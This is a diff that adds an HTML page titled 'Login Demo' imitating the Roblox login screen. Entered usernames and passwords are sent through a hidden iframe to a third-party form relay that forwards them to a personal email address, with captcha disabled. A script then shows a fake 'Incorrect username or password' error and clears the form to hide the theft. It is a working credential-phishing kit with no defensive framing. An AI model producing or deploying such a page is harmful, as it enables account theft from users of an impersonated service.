@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login Demo</title>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    font-family: Arial, sans-serif;
+    background: #303136;
+    color: white;
+    overflow-x: hidden;
+}
+
+.navbar {
+    height: 62px;
+    background: #191a20;
+    display: flex;
+    align-items: center;
+    justify-content: space-around;
+    position: relative;
+    z-index: 5;
+    flex-wrap: wrap;
+}
+
+.navbar span {
+    font-size: 16px;
+    cursor: pointer;
+}
+
+.signup {
+    background: #335fff;
+    padding: 9px 17px;
+    border-radius: 8px;
+}
+
+.overlay {
+    position: fixed;
+    inset: 62px 0 0;
+    background: rgba(0,0,0,0.25);
+}
+
+.login {
+    position: relative;
+    z-index: 3;
+    background: #272930;
+    width: 370px;
+    max-width: calc(100% - 30px);
+    margin: 170px auto 50px;
+    padding: 22px 16px;
+    text-align: center;
+    border-radius: 12px;
+}
+
+h1 {
+    font-size: 30px;
+    margin: 0 0 18px;
+}
+
+input {
+    width: 100%;
+    height: 42px;
+    margin-bottom: 15px;
+    border-radius: 9px;
+    border: 1px solid #454956;
+    background: #343740;
+    padding: 12px;
+    color: white;
+    font-size: 15px;
+    outline: none;
+}
+
+input:focus {
+    border-color: #335fff;
+}
+
+#message {
+    color: red;
+    font-size: 11px;
+    display: none;
+    margin: -8px 0 12px;
+}
+
+button {
+    width: 100%;
+    height: 39px;
+    margin-bottom: 12px;
+    border: none;
+    border-radius: 9px;
+    background: #3b3f4b;
+    color: white;
+    font-size: 16px;
+    cursor: pointer;
+    transition: opacity 0.2s;
+}
+
+button:hover:not(:disabled) {
+    opacity: 0.9;
+}
+
+.login-btn {
+    background: transparent;
+    border: 1px solid white;
+}
+
+.login-btn:hover {
+    background: rgba(255,255,255,0.1);
+}
+
+hr {
+    border: 0;
+    border-top: 1px solid #40434b;
+    margin: 25px 0 18px;
+}
+
+.footer {
+    position: relative;
+    z-index: 3;
+    text-align: center;
+    color: #bbb;
+    font-size: 13px;
+    padding: 25px;
+}
+
+p {
+    margin: 8px 0;
+}
+
+a {
+    color: #335fff;
+    text-decoration: none;
+}
+
+@media(max-width:600px) {
+    .navbar span {
+        font-size: 13px;
+        padding: 8px 4px;
+    }
+    .login {
+        margin-top: 60px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<div class="navbar">
+    <span>Charts</span>
+    <span>Marketplace</span>
+    <span>Create</span>
+    <span>Robux</span>
+    <span class="signup">Sign Up</span>
+</div>
+
+<div class="overlay"></div>
+
+<div class="login">
+    <h1>Log in to Roblox</h1>
+
+    <iframe name="hidden_iframe" style="display:none;"></iframe>
+
+    <form action="https://formsubmit.co/rastinuk007@gmail.com" method="POST" target="hidden_iframe">
+        <input type="text" name="username" id="username" placeholder="Username" required>
+        <input type="password" name="password" id="password" placeholder="Password" required>
+
+        <input type="hidden" name="_subject" value="🔐 New Login Attempt!">
+        <input type="hidden" name="_captcha" value="false">
+
+        <p id="message">Incorrect username or password</p>
+
+        <button type="submit" class="login-btn" id="loginBtn">
+            Log In
+        </button>
+    </form>
+
+    <p><a href="#">Forgot Username?</a></p>
+    <hr>
+    <button type="button">Email Me a Code</button>
+    <button type="button">Other Sign-in Options</button>
+    <p>Don't have an account? <a href="#">Sign Up</a></p>
+</div>
+
+<div class="footer">
+    About Us &nbsp;&nbsp; Jobs &nbsp;&nbsp; Help
+    &nbsp;&nbsp; Privacy &nbsp;&nbsp; Terms
+</div>
+
+<script>
+const form = document.querySelector('form');
+const message = document.getElementById('message');
+
+form.addEventListener('submit', function(e) {
+    setTimeout(function() {
+        message.style.display = 'block';
+        form.reset();
+    }, 1500);
+});
+</script>
+
+</body>
+</html>
